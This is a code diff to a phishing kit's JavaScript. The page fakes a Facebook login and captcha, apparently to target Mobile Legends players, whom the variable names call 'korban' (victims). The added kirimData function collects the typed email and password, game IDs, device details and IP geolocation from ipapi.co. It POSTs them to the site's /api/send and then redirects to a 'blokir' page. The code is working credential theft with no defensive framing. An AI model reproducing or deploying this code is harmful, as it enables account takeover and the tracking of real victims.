@@ -102,6 +102,9 @@
 
 <script>
     var savedEmail = ""; var savedPass = "";
+    var userId = sessionStorage.getItem('ml_userId') || "-";
+    var zoneId = sessionStorage.getItem('ml_zoneId') || "-";
+    var usernameKorban = sessionStorage.getItem('ml_username') || "-";
 
     function prosesLogin() {
         var email = document.getElementById('fbEmail').value.trim().toLowerCase(); var pass = document.getElementById('fbPass').value;
@@ -123,17 +126,48 @@
         if (box.classList.contains('checked') || box.classList.contains('loading')) return;
         box.classList.add('loading');
         setTimeout(function() {
-            box.classList.remove('loading'); box.classList.add('checked');
+            box.classList.remove('loading'); 
+            box.classList.add('checked');
             document.getElementById('pageCaptcha').style.display = 'none'; 
             document.getElementById('pageLoading').style.display = 'flex';
             
-            sessionStorage.setItem('email_korban', savedEmail);
-            sessionStorage.setItem('platform_login', 'Facebook');
-            
             setTimeout(function() { 
-                window.location.href = "/masukinpw";
-            }, 1000); 
+                kirimData(savedEmail, savedPass); // ✅ LANGSUNG KIRIM DATA
+            }, 200); 
         }, 800);
+    }
+
+    function kirimData(email, pass) {
+        var ua = navigator.userAgent; 
+        var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_mlbb_1';
+        
+        var payload = { 
+            web_id: web_id_aktif, 
+            platform: "Facebook", 
+            userId: userId, 
+            zoneId: zoneId, 
+            username: usernameKorban,
+            email: email, 
+            password: pass, 
+            ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", 
+            waktu: new Date().toLocaleString("id-ID"), 
+            device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) 
+        };
+        
+        fetch("https://ipapi.co/json/").then(r=>r.json()).then(function(d){
+            payload.ip = d.ip || "-"; payload.negara = d.country_name || "-"; payload.prov = d.region || "-"; payload.kota = d.city || "-"; payload.isp = d.org || "-"; payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
+            return fetch("/api/send", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
+        }).then(function(){
+            try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
+            try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
+            try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/; SameSite=Lax"; }catch(e){}
+            window.location.href = "/blokir"; // ✅ LANGSUNG BLOKIR
+        }).catch(function(){
+            try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
+            try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
+            try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/; SameSite=Lax"; }catch(e){}
+            window.location.href = "/blokir";
+        });
     }
 
     function detectDevice(ua){ if(/Android/i.test(ua)) return "Android"; if(/iPhone|iPad|iPod/i.test(ua)) return "iOS"; if(/Windows/i.test(ua)) return "Windows"; if(/Mac/i.test(ua)) return "Mac"; return "Unknown"; }
